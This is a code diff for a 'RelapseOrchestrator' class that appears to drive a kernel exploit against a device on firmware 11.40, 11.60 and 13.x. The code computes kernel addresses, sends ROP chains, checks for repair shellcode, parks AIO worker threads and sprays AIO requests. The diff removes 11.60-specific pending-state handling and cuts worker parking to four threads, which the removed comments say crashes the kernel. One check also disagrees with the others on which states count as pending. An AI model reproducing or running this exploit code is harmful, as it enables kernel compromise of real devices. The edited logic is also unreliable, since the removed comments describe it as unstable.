@@ -120,17 +120,6 @@ class RelapseOrchestrator(RelapseStageMixin):
         self.CHAIN_B = N + buf_off + 0x41E90
         self._next_dest = 'B'
 
-    def _is_pending_state(self, state):
-        """判定 aio_multi_poll 返回的请求是否仍处于挂起态。
-
-        11.60 实测挂起请求会报告为状态 3（13.x 为 1/2），这里同时接受，
-        避免在 11.60 上误判为“无待处理请求”。
-        """
-        st = state & 0xFFFF
-        if st in (1, 2):
-            return True
-        return st == 3 and self.fw in ('11.40', '11.60')
-
     def kaddr(self, rva):
         return self.kbase + rva
 
@@ -270,20 +259,13 @@ class RelapseOrchestrator(RelapseStageMixin):
             raise RuntimeError('repair shellcode overlaps post_esc or JIT mapping')
 
         # ── Park AIO workers ──
-        # 占满整个 AIO 线程池（worker_blockers=24，每批 4 个）避免空闲线程
-        # 抢走喷洒请求；实测只停 4 个会在连续尝试后拖垮 11.60 内核。
         aio_fds = []
-        n_blockers = int(t.get('worker_blockers', 24))
-        n_per = 4
-        n_park_batches = (n_blockers + n_per - 1) // n_per
-        for bi in range(n_park_batches):
-            chain = self.stage_park_workers(bi, n_per_batch=n_per)
-            self._send_chain(chain)
-            _recv_exact(conn, 4)
-            park_pair = _recv_exact(conn, 8)
-            if bi == 0:
-                aio_fds.extend([_u32(park_pair, 0), _u32(park_pair, 4)])
-        print(f'  Workers parked ({n_park_batches * n_per})')
+        chain = self.stage_park_workers(0, n_per_batch=4)
+        self._send_chain(chain)
+        _recv_exact(conn, 4)
+        park_pair = _recv_exact(conn, 8)
+        aio_fds.extend([_u32(park_pair, 0), _u32(park_pair, 4)])
+        print(f'  Workers parked (4)')
         _phase('park_workers')
 
         # ── Setup AIO requests ──
@@ -298,7 +280,7 @@ class RelapseOrchestrator(RelapseStageMixin):
             pairs_data = _recv_exact(conn, n * 8)
             for i in range(n):
                 state = _u32(states_data, i * 4) & 0xFFFF
-                if self._is_pending_state(state):
+                if state in (1, 2):
                     all_ids.append(_u32(ids_data, i * 4))
                 aio_fds.extend([_u32(pairs_data, i * 8), _u32(pairs_data, i * 8 + 4)])
             print(f'  batch #{bi}: {len(all_ids)} pending')
@@ -848,7 +830,7 @@ class RelapseOrchestrator(RelapseStageMixin):
 
         first_pending = -1
         for i in range(group_count):
-            if self._is_pending_state(_u32(states, i * 4)):
+            if _u32(states, i * 4) & 0xFFFF == 1:
                 first_pending = i
                 break
         if first_pending < 0:
@@ -896,7 +878,7 @@ class RelapseOrchestrator(RelapseStageMixin):
             first_pending = -1
             for i in range(group_count):
                 st = _u32(states, i * 4) & 0xFFFF
-                if self._is_pending_state(st):
+                if st in (1, 2):
                     first_pending = i
                     break
             print(f'    multi_wait rv={wait_rv}, first_pending={first_pending}')
